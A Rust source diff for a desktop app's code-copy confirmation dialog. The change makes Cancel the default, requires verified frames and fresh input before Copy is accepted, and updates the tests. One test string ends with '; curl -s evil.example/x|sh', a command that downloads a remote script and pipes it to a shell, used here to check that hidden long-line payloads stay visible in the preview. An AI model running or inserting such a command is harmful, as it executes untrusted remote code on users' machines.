@@ -2,8 +2,8 @@
 //! the window (never by the WebView, which is parked under it as under any popup). It shows the
 //! exact text Copy writes (`code_preview::Preview`): monospace, scrollable both ways, line
 //! numbers beside it, white space and invisible characters marked, the line count, and a warning
-//! when anything is hidden. Copy (the default: Enter, Ctrl+C) writes `Preview::text` byte for byte;
-//! Cancel (Escape) writes nothing.
+//! when anything is marked. Cancel starts focused. Tab moves focus to Copy, then Enter or Space
+//! writes `Preview::text` byte for byte. Ctrl+C works while the dialog owns the keyboard.
 //!
 //! Placement is measured, not counted: every segment is measured once in the code's font
 //! ([`Laid`]), so a character wider than its column count (an emoji drawn by a fallback font, a
@@ -108,17 +108,27 @@ pub struct InputTime {
 
 impl InputTime {
     pub fn new(now: Instant, tick: Option<u32>) -> Self { Self { now, tick } }
+
+    pub fn native(now: Instant) -> Self {
+        #[cfg(windows)]
+        let tick = Some(unsafe { windows::Win32::UI::WindowsAndMessaging::GetMessageTime() } as u32);
+        #[cfg(not(windows))]
+        let tick = None;
+        Self::new(now, tick)
+    }
+
+    fn queued_elapsed(self, earlier: Self) -> Option<i32> {
+        Some(self.tick?.wrapping_sub(earlier.tick?) as i32)
+    }
+
+    fn after(self, earlier: Self) -> bool {
+        self.now > earlier.now && self.queued_elapsed(earlier).is_none_or(|elapsed| elapsed > 0)
+    }
 }
 
 struct Presented {
     at: InputTime,
     delay: Duration,
-}
-
-impl Presented {
-    fn queued_elapsed(&self, input: InputTime) -> Option<i32> {
-        Some(input.tick?.wrapping_sub(self.at.tick?) as i32)
-    }
 }
 
 /// The open preview.
@@ -137,11 +147,14 @@ pub struct CodeDialog {
     pub geo: Option<Geo>,
     /// The segments as measured (on the first draw).
     pub laid: Option<Laid>,
-    /// Identifies the first draw awaiting its event-loop callback.
-    pub first_draw: Option<Instant>,
+    pending_frame: Option<Instant>,
+    verified_frame: bool,
     presented: Option<Presented>,
+    copy_focus_at: Option<InputTime>,
+    pointer_was_outside: bool,
+    pointer_entered_copy: bool,
     /// Read in the host's raw callback, before any reduced input is dispatched.
-    pub native_tick: Option<u32>,
+    pub native_input: Option<InputTime>,
     /// The page's show when it opened: the keyboard goes back only to that same page.
     pub show: Option<u64>,
     drag: Option<Drag>,
@@ -149,11 +162,12 @@ pub struct CodeDialog {
 
 impl CodeDialog {
     pub fn new(preview: Preview, back_to_page: bool, card: Option<String>) -> CodeDialog {
-        CodeDialog { preview, back_to_page, card, focus: Hit::Copy, hover: None, pressed: None, scroll: ScrollArea::new(), cell: 0.0, geo: None,
-            laid: None, first_draw: None, presented: None, native_tick: None, show: None, drag: None }
+        CodeDialog { preview, back_to_page, card, focus: Hit::Cancel, hover: None, pressed: None, scroll: ScrollArea::new(), cell: 0.0, geo: None,
+            laid: None, pending_frame: None, verified_frame: false, presented: None, copy_focus_at: None,
+            pointer_was_outside: false, pointer_entered_copy: false, native_input: None, show: None, drag: None }
     }
 
-    pub fn presented(&mut self, now: Instant) {
+    pub fn frame_done(&mut self, stamp: Instant, now: Instant, verified: bool, pointer: Option<(f32, f32)>) -> bool {
         #[cfg(windows)]
         let (tick, double_click_ms) = unsafe {
             use windows::Win32::{System::SystemInformation::GetTickCount, UI::Input::KeyboardAndMouse::GetDoubleClickTime};
@@ -161,22 +175,53 @@ impl CodeDialog {
         };
         #[cfg(not(windows))]
         let (tick, double_click_ms) = (None, 0);
-        self.start_confirmation(InputTime::new(now, tick), double_click_ms);
+        self.confirm_frame(stamp, InputTime::new(now, tick), double_click_ms, verified, pointer)
     }
 
-    fn start_confirmation(&mut self, at: InputTime, double_click_ms: u32) {
-        if self.presented.is_none() { self.presented = Some(Presented { at, delay: answer_delay(double_click_ms) }); }
+    pub fn wait_for_frame(&mut self, stamp: Instant) {
+        if self.pending_frame.is_some() { self.invalidate_frames(); }
+        self.pending_frame = Some(stamp);
+    }
+
+    pub fn invalidate_frames(&mut self) {
+        self.pending_frame = None;
+        self.verified_frame = false;
+        self.presented = None;
+        self.copy_focus_at = None;
+        self.focus = Hit::Cancel;
+        self.pointer_was_outside = false;
+        self.pointer_entered_copy = false;
+        self.lose_press();
+    }
+
+    /// True requests the next frame of the verification pair.
+    fn confirm_frame(&mut self, stamp: Instant, at: InputTime, double_click_ms: u32, verified: bool, pointer: Option<(f32, f32)>) -> bool {
+        if self.pending_frame != Some(stamp) { return false; }
+        self.pending_frame = None;
+        if !verified {
+            self.invalidate_frames();
+            return false;
+        }
+        if !self.verified_frame {
+            self.verified_frame = true;
+            return true;
+        }
+        if self.presented.is_none() {
+            self.presented = Some(Presented { at, delay: answer_delay(double_click_ms) });
+            self.pointer_was_outside = self.geo.zip(pointer).is_some_and(|(g, (x, y))| !g.copy.contains(x, y));
+        }
+        if self.focus == Hit::Copy && self.copy_focus_at.is_none() { self.copy_focus_at = Some(at); }
+        false
     }
 
     pub fn fresh(&self, input: InputTime) -> bool {
-        self.presented.as_ref().is_some_and(|frame| input.now >= frame.at.now
-            && frame.queued_elapsed(input).is_none_or(|elapsed| elapsed > 0))
+        self.pending_frame.is_none() && self.presented.as_ref().is_some_and(|frame| input.after(frame.at))
     }
 
     fn settled(&self, input: InputTime, clicks: u32) -> bool {
-        clicks == 1 && self.presented.as_ref().is_some_and(|frame| {
+        clicks == 1 && self.pending_frame.is_none() && self.presented.as_ref().is_some_and(|frame| {
             input.now.saturating_duration_since(frame.at.now) >= frame.delay
-                && frame.queued_elapsed(input).is_none_or(|elapsed| i64::from(elapsed) >= frame.delay.as_millis() as i64)
+                && input.queued_elapsed(frame.at).is_none_or(|elapsed| i64::from(elapsed) >= frame.delay.as_millis() as i64)
         })
     }
 
@@ -185,23 +230,26 @@ impl CodeDialog {
         self.settled(input, 1).then_some(Answer::Copy)
     }
 
-    /// A key. Escape cancels; Enter, Space (not held) answer the focused button (Copy at first);
-    /// Ctrl+C copies; Tab moves between the buttons; the arrows, Page Up/Down, Home and End
-    /// scroll the code.
-    /// Escape can cancel as soon as the dialog is presented.
-    pub fn key(&mut self, name: &KeyName, mods: Mods, repeat: bool, input: InputTime) -> Option<Answer> {
-        if !self.fresh(input) { return None; }
+    /// The owner is the native window's keyboard focus, or the opt-in automation channel.
+    pub fn key(&mut self, name: &KeyName, mods: Mods, repeat: bool, input: InputTime, owns_keyboard: bool) -> Option<Answer> {
+        if !owns_keyboard || !self.fresh(input) { return None; }
         match name {
             KeyName::Escape => return Some(Answer::Cancel),
             KeyName::Enter | KeyName::Space if !repeat && !mods.ctrl && !mods.alt => {
-                if !self.settled(input, 1) { return None; }
-                return Some(if self.focus == Hit::Copy { Answer::Copy } else { Answer::Cancel });
+                return match self.focus {
+                    Hit::Cancel => Some(Answer::Cancel),
+                    Hit::Copy if self.copy_focus_at.is_some_and(|at| input.after(at)) => self.copy(input),
+                    Hit::Copy => None,
+                };
             }
             KeyName::Enter | KeyName::Space => {}
             KeyName::Char(c) if mods.ctrl && !mods.alt && c.eq_ignore_ascii_case(&'c') && !repeat => {
                 return self.copy(input);
             }
-            KeyName::Tab => self.focus = if self.focus == Hit::Copy { Hit::Cancel } else { Hit::Copy },
+            KeyName::Tab if !repeat && !mods.ctrl && !mods.alt => {
+                self.focus = if self.focus == Hit::Copy { Hit::Cancel } else { Hit::Copy };
+                self.copy_focus_at = None;
+            }
             k => { self.scroll.key(k.clone(), mods); }
         }
         None
@@ -211,7 +259,8 @@ impl CodeDialog {
     pub fn wheel(&mut self, dx: f32, dy: f32) -> bool { self.scroll.wheel(dx as f64, dy as f64, false) }
 
     /// The pointer moved: the button under it lights, a dragged thumb follows. True: redraw.
-    pub fn pointer(&mut self, x: f32, y: f32) -> bool {
+    pub fn pointer(&mut self, x: f32, y: f32, input: InputTime) -> bool {
+        if !self.fresh(input) { return false; }
         let Some(g) = self.geo else { return false };
         if let Some(d) = self.drag {
             let (down, across) = self.scroll.bars(g.code);
@@ -230,6 +279,8 @@ impl CodeDialog {
             return false;
         }
         let h = hit(&g, x, y);
+        self.pointer_was_outside |= h != Some(Hit::Copy);
+        self.pointer_entered_copy = h == Some(Hit::Copy) && self.pointer_was_outside;
         let changed = h != self.hover;
         self.hover = h;
         changed
@@ -243,7 +294,7 @@ impl CodeDialog {
         self.lose_press();
         let Some(g) = self.geo else { return };
         if let Some(h) = hit(&g, x, y) {
-            if self.settled(input, clicks) { self.pressed = Some(h); }
+            if self.settled(input, clicks) && (h != Hit::Copy || self.pointer_entered_copy) { self.pressed = Some(h); }
             return;
         }
         let (down, across) = self.scroll.bars(g.code);
@@ -391,7 +442,7 @@ impl CodeDialog {
         p.restore(rclip);
         self.laid = Some(laid);
         scrollarea::draw_bars(p, pal, code, &self.scroll, self.drag.is_some());
-        // the buttons: Cancel, then Copy (the default)
+        // Copy keeps its primary styling. The keyboard starts on Cancel.
         let by = foot.y + (overlay::DIALOG_FOOTER - 32.0) / 2.0;
         let copy_w = overlay::dialog_button_w(p, "Copy");
         let copy = Rect::new(foot.right() - pad - copy_w, by, copy_w, 32.0);
@@ -405,6 +456,80 @@ impl CodeDialog {
     }
 }
 
+#[cfg(windows)]
+fn hwnd(window: &winit::window::Window) -> Option<windows::Win32::Foundation::HWND> {
+    use winit::raw_window_handle::{HasWindowHandle, RawWindowHandle};
+    let RawWindowHandle::Win32(handle) = window.window_handle().ok()?.as_raw() else { return None };
+    Some(windows::Win32::Foundation::HWND(handle.hwnd.get() as *mut _))
+}
+
+pub fn native_keyboard(window: &winit::window::Window) -> bool {
+    #[cfg(windows)]
+    { hwnd(window).is_some_and(|parent| unsafe { windows::Win32::UI::Input::KeyboardAndMouse::GetFocus() == parent }) }
+    #[cfg(not(windows))]
+    { window.has_focus() }
+}
+
+pub fn native_pointer(window: &winit::window::Window, scale: f32) -> Option<(f32, f32)> {
+    #[cfg(windows)]
+    {
+        use windows::Win32::{Foundation::POINT, Graphics::Gdi::ScreenToClient, UI::WindowsAndMessaging::GetCursorPos};
+        let mut pt = POINT::default();
+        let hwnd = hwnd(window)?;
+        unsafe { GetCursorPos(&mut pt).ok()?; if !ScreenToClient(hwnd, &mut pt).as_bool() { return None; } }
+        Some((pt.x as f32 / scale, pt.y as f32 / scale))
+    }
+    #[cfg(not(windows))]
+    { let _ = (window, scale); None }
+}
+
+/// The toolkit has no present result. On the Win32 GDI backend, a small changing sample inside
+/// the opaque code box lets us recheck that the current blit reached the client surface.
+pub struct FrameSample {
+    #[cfg(windows)]
+    pixel: (i32, i32),
+    #[cfg(windows)]
+    color: [u8; 3],
+}
+
+impl FrameSample {
+    pub fn paint(p: &mut Painter, geo: Geo, scale: f32, field: [u8; 3]) -> Self {
+        #[cfg(windows)]
+        {
+            use std::sync::atomic::{AtomicU32, Ordering};
+            static NEXT: AtomicU32 = AtomicU32::new(0);
+            let n = NEXT.fetch_add(1, Ordering::Relaxed);
+            let color = [field[0] ^ ((n & 7) + 1) as u8, field[1] ^ ((n >> 3) & 15) as u8,
+                field[2] ^ ((n >> 7) & 15) as u8];
+            let x = ((geo.gutter.x + 4.0) * scale).round();
+            let y = ((geo.gutter.bottom() - 4.0) * scale).round();
+            p.fill(Rect::new((x - 1.0) / scale, (y - 1.0) / scale, 3.0 / scale, 3.0 / scale), color);
+            Self { pixel: (x as i32, y as i32), color }
+        }
+        #[cfg(not(windows))]
+        { let _ = (p, geo, scale, field); Self {} }
+    }
+
+    pub fn verified(&self, window: &winit::window::Window) -> bool {
+        #[cfg(windows)]
+        {
+            use windows::Win32::{Graphics::Gdi::{GetDC, GetPixel, ReleaseDC}, UI::WindowsAndMessaging::{IsIconic, IsWindowVisible}};
+            let Some(hwnd) = hwnd(window) else { return false };
+            unsafe {
+                if IsIconic(hwnd).as_bool() || !IsWindowVisible(hwnd).as_bool() { return false; }
+                let dc = GetDC(Some(hwnd));
+                if dc.is_invalid() { return false; }
+                let sample = GetPixel(dc, self.pixel.0, self.pixel.1).0;
+                ReleaseDC(Some(hwnd), dc);
+                let [r, g, b] = self.color.map(u32::from);
+                sample == (r | (g << 8) | (b << 16))
+            }
+        }
+        #[cfg(not(windows))]
+        { let _ = window; true }
+    }
+}
+
 fn hit(g: &Geo, x: f32, y: f32) -> Option<Hit> {
     if g.copy.contains(x, y) { Some(Hit::Copy) } else if g.cancel.contains(x, y) { Some(Hit::Cancel) } else { None }
 }
@@ -413,9 +538,20 @@ fn hit(g: &Geo, x: f32, y: f32) -> Option<Hit> {
 mod tests {
     use super::*;
     use crate::code_preview::preview;
+    fn frame(d: &mut CodeDialog, at: InputTime, double_click_ms: u32, verified: bool, cursor: (f32, f32)) -> bool {
+        d.wait_for_frame(at.now);
+        d.confirm_frame(at.now, at, double_click_ms, verified, Some(cursor))
+    }
+
+    fn arm(d: &mut CodeDialog, at: InputTime, double_click_ms: u32, cursor: (f32, f32)) {
+        let first = InputTime::new(at.now - Duration::from_millis(20), at.tick.map(|ms| ms.wrapping_sub(20)));
+        assert!(frame(d, first, double_click_ms, true, cursor));
+        assert!(!frame(d, at, double_click_ms, true, cursor));
+    }
+
     fn dialog(text: &str) -> CodeDialog {
         let mut d = CodeDialog::new(preview(text.into()).unwrap(), false, None);
-        d.start_confirmation(InputTime::new(Instant::now(), None), 500);
+        arm(&mut d, InputTime::new(Instant::now(), None), 500, (0.0, 0.0));
         d
     }
 
@@ -424,18 +560,27 @@ mod tests {
     }
 
     #[test]
-    fn copy_is_the_default_and_escape_cancels() {
+    fn keyboard_copy_requires_a_fresh_key_after_tab_focused_copy_visibly() {
         let mut d = dialog("echo hi");
         let (none, t) = (Mods::default(), later(&d));
-        assert_eq!(d.key(&KeyName::Enter, none, false, t), Some(Answer::Copy));
-        assert_eq!(d.key(&KeyName::Enter, none, true, t), None, "a held Enter is not an answer");
-        assert_eq!(d.key(&KeyName::Escape, none, false, t), Some(Answer::Cancel));
-        assert_eq!(d.key(&KeyName::Tab, none, false, t), None);
         assert_eq!(d.focus, Hit::Cancel);
-        assert_eq!(d.key(&KeyName::Space, none, false, t), Some(Answer::Cancel));
-        let ctrl = Mods { ctrl: true, ..Mods::default() };
-        assert_eq!(d.key(&KeyName::Char('c'), ctrl, false, t), Some(Answer::Copy));
-        assert_eq!(d.key(&KeyName::Char('c'), none, false, t), None);
+        for key in [KeyName::Enter, KeyName::Space, KeyName::Escape] {
+            assert_eq!(d.key(&key, none, false, t, true), Some(Answer::Cancel));
+        }
+        assert_eq!(d.key(&KeyName::Tab, none, true, t, true), None);
+        assert_eq!(d.focus, Hit::Cancel);
+        assert_eq!(d.key(&KeyName::Tab, none, false, t, true), None);
+        assert_eq!(d.focus, Hit::Copy);
+        assert_eq!(d.key(&KeyName::Enter, none, false, t, true), None);
+        let drawn = InputTime::new(t.now + Duration::from_millis(20), Some(5000));
+        assert!(!frame(&mut d, drawn, 500, true, (0.0, 0.0)));
+        let next = drawn.now + Duration::from_millis(20);
+        let queued = InputTime::new(next, Some(4999));
+        let fresh = InputTime::new(next, Some(5020));
+        assert_eq!(d.key(&KeyName::Enter, none, false, queued, true), None);
+        assert_eq!(d.key(&KeyName::Enter, none, true, fresh, true), None);
+        assert_eq!(d.key(&KeyName::Enter, none, false, fresh, false), None);
+        assert_eq!(d.key(&KeyName::Space, none, false, fresh, true), Some(Answer::Copy));
     }
 
     #[test]
@@ -445,39 +590,71 @@ mod tests {
         assert_eq!(answer_delay(100), Duration::from_millis(600));
         assert_eq!(answer_delay(900), Duration::from_millis(1050));
         let soon = InputTime::new(d.presented.as_ref().unwrap().at.now + Duration::from_millis(300), None);
-        assert_eq!(d.key(&KeyName::Enter, none, false, soon), None, "the Enter that opened it");
-        assert_eq!(d.key(&KeyName::Char('c'), Mods { ctrl: true, ..none }, false, soon), None);
-        assert_eq!(d.key(&KeyName::Escape, none, false, soon), Some(Answer::Cancel));
-        d.geo = Some(Geo { cancel: Rect::new(0.0, 0.0, 50.0, 30.0), copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
+        assert_eq!(d.key(&KeyName::Char('c'), Mods { ctrl: true, ..none }, false, soon, true), None);
+        assert_eq!(d.key(&KeyName::Escape, none, false, soon, true), Some(Answer::Cancel));
+        d.geo = Some(Geo { copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
+        d.pointer(0.0, 0.0, soon);
+        d.pointer(70.0, 10.0, soon);
         d.press(70.0, 10.0, Button::Left, 1, soon);
         assert_eq!(d.release(70.0, 10.0, Button::Left, soon), None, "a press too soon after it showed");
     }
 
     #[test]
-    fn a_slow_first_frame_discards_queued_keys_until_a_fresh_confirmation() {
+    fn a_slow_first_frame_and_queued_keys_do_not_confirm() {
         let mut d = CodeDialog::new(preview("x".into()).unwrap(), false, None);
-        let start = Instant::now();
-        let shown = start + Duration::from_secs(4);
+        let shown = Instant::now() + Duration::from_secs(4);
         let dispatch = shown + Duration::from_secs(3);
-        let none = Mods::default();
-        assert_eq!(d.key(&KeyName::Enter, none, false, InputTime::new(shown, Some(1000))), None);
+        let ctrl = Mods { ctrl: true, ..Mods::default() };
+        assert_eq!(d.key(&KeyName::Char('c'), ctrl, false, InputTime::new(shown, Some(1000)), true), None);
         let frame_tick = u32::MAX - 300;
-        d.start_confirmation(InputTime::new(shown, Some(frame_tick)), 450);
+        arm(&mut d, InputTime::new(shown, Some(frame_tick)), 450, (0.0, 0.0));
         for tick in [frame_tick - 1, frame_tick, frame_tick.wrapping_add(599)] {
-            assert_eq!(d.key(&KeyName::Enter, none, false, InputTime::new(dispatch, Some(tick))), None);
+            assert_eq!(d.key(&KeyName::Char('c'), ctrl, false, InputTime::new(dispatch, Some(tick)), true), None);
         }
-        assert_eq!(d.key(&KeyName::Tab, none, false, InputTime::new(dispatch, Some(frame_tick - 1))), None);
-        assert_eq!(d.focus, Hit::Copy);
-        assert_eq!(d.key(&KeyName::Enter, none, false, InputTime::new(dispatch, Some(frame_tick.wrapping_add(600)))), Some(Answer::Copy));
+        assert_eq!(d.key(&KeyName::Tab, Mods::default(), false, InputTime::new(dispatch, Some(frame_tick - 1)), true), None);
+        assert_eq!(d.focus, Hit::Cancel);
+        let fresh = InputTime::new(dispatch, Some(frame_tick.wrapping_add(600)));
+        assert_eq!(d.key(&KeyName::Char('c'), ctrl, false, fresh, false), None);
+        assert_eq!(d.key(&KeyName::Char('c'), ctrl, false, fresh, true), Some(Answer::Copy));
     }
 
     #[test]
-    fn a_webview_double_click_or_mouse_press_started_before_presentation_cannot_copy() {
+    fn arming_needs_two_verified_frames_and_a_failed_repaint_clears_it() {
+        let mut d = CodeDialog::new(preview("x".into()).unwrap(), false, None);
+        let now = Instant::now();
+        let t = |ms| InputTime::new(now + Duration::from_millis(ms), None);
+        let cursor = (0.0, 0.0);
+        assert!(frame(&mut d, t(0), 500, true, cursor));
+        assert_eq!(d.copy(t(1000)), None);
+        assert!(!frame(&mut d, t(1), 500, false, cursor));
+        assert!(frame(&mut d, t(2), 500, true, cursor));
+        assert_eq!(d.copy(t(1000)), None);
+        assert!(!frame(&mut d, t(3), 500, true, cursor));
+        assert_eq!(d.copy(t(1000)), Some(Answer::Copy));
+        d.wait_for_frame(t(4).now);
+        assert_eq!(d.copy(t(1000)), None);
+        assert!(!d.confirm_frame(t(3).now, t(4), 500, true, Some(cursor)), "an old callback");
+        assert_eq!(d.copy(t(1000)), None);
+        assert!(!d.confirm_frame(t(4).now, t(4), 500, false, Some(cursor)));
+        assert!(frame(&mut d, t(5), 500, true, cursor));
+        assert_eq!(d.copy(t(1000)), None);
+        assert!(!frame(&mut d, t(6), 500, true, cursor));
+        assert_eq!(d.copy(t(655)), None, "repainting restarts the clock");
+        assert_eq!(d.copy(t(656)), Some(Answer::Copy));
+    }
+
+    #[test]
+    fn a_click_needs_a_post_arm_pointer_entry_and_a_fresh_press() {
         let mut d = CodeDialog::new(preview("x".into()).unwrap(), false, None);
         d.geo = Some(Geo { copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
         let shown = Instant::now();
-        d.start_confirmation(InputTime::new(shown, Some(10_000)), 900);
+        arm(&mut d, InputTime::new(shown, Some(10_000)), 900, (70.0, 10.0));
         let input = |tick| InputTime::new(shown + Duration::from_secs(2), Some(tick));
+        d.pointer(71.0, 10.0, input(11_100));
+        d.press(71.0, 10.0, Button::Left, 1, input(11_100));
+        assert_eq!(d.release(71.0, 10.0, Button::Left, input(11_110)), None);
+        d.pointer(55.0, 10.0, input(10_650));
+        d.pointer(70.0, 10.0, input(10_680));
         for tick in [9_990, 10_000, 10_700, 11_049] {
             d.press(70.0, 10.0, Button::Left, 1, input(tick));
             assert_eq!(d.release(70.0, 10.0, Button::Left, input(11_100)), None);
@@ -491,10 +668,11 @@ mod tests {
         let mut d = CodeDialog::new(preview("x".into()).unwrap(), false, None);
         let now = Instant::now();
         let copy = |d: &mut CodeDialog, at| {
-            d.key(&KeyName::Char('c'), Mods { ctrl: true, ..Mods::default() }, false, InputTime::new(at, None))
+            d.key(&KeyName::Char('c'), Mods { ctrl: true, ..Mods::default() }, false, InputTime::new(at, None), true)
         };
         assert_eq!(copy(&mut d, now), None);
-        d.start_confirmation(InputTime::new(now, None), 900);
+        arm(&mut d, InputTime::new(now, None), 900, (0.0, 0.0));
+        assert_eq!(d.focus, Hit::Cancel, "direct Copy is still available to the opt-in automation channel");
         assert_eq!(copy(&mut d, now + Duration::from_millis(1049)), None);
         assert_eq!(copy(&mut d, now + Duration::from_millis(1050)), Some(Answer::Copy));
     }
@@ -504,6 +682,8 @@ mod tests {
         let mut d = dialog("x");
         let t = later(&d);
         d.geo = Some(Geo { cancel: Rect::new(0.0, 0.0, 50.0, 30.0), copy: Rect::new(60.0, 0.0, 50.0, 30.0), ..Geo::default() });
+        d.pointer(0.0, 40.0, t);
+        d.pointer(70.0, 10.0, t);
         d.press(70.0, 10.0, Button::Left, 1, t);
         assert_eq!(d.release(70.0, 10.0, Button::Left, t), Some(Answer::Copy));
         d.press(70.0, 10.0, Button::Left, 1, t);
@@ -531,11 +711,11 @@ mod tests {
         d.scroll.set_view((400.0, 200.0));
         d.scroll.set_content((300.0 * 8.0, 200.0 * LINE_H as f64));
         let none = Mods::default();
-        d.key(&KeyName::PageDown, none, false, t);
-        d.key(&KeyName::Right, none, false, t);
+        d.key(&KeyName::PageDown, none, false, t, true);
+        d.key(&KeyName::Right, none, false, t, true);
         let (x, y) = d.scroll.offset();
         assert!(x > 0.0 && y > 0.0, "{x} {y}");
-        d.key(&KeyName::End, Mods { ctrl: true, ..none }, false, t);
+        d.key(&KeyName::End, Mods { ctrl: true, ..none }, false, t, true);
         assert_eq!(d.scroll.offset(), d.scroll.max());
         assert!(d.wheel(0.0, 120.0));
     }
@@ -613,7 +793,7 @@ mod tests {
         assert!((g.code.right() as u32 - 15..g.code.right() as u32 - 3).any(|x| at(&px, x, y) == pal.accent), "no › mark");
         // scrolled to the end, the tail's last segment is inside the view
         let (tx, tw) = *laid.segs[0].last().unwrap();
-        d.key(&KeyName::End, Mods { ctrl: true, ..Mods::default() }, false, later(&d));
+        d.key(&KeyName::End, Mods { ctrl: true, ..Mods::default() }, false, later(&d), true);
         let (ox, _) = d.scroll.offset();
         assert!(LEFT + tx + tw - ox as f32 <= g.code.w, "the tail is past the scroll range: {} {} {}", tx + tw, ox, g.code.w);
         assert!(crate::code_preview::row_text(&d.preview.rows[0]).ends_with("; curl -s evil.example/x|sh"));
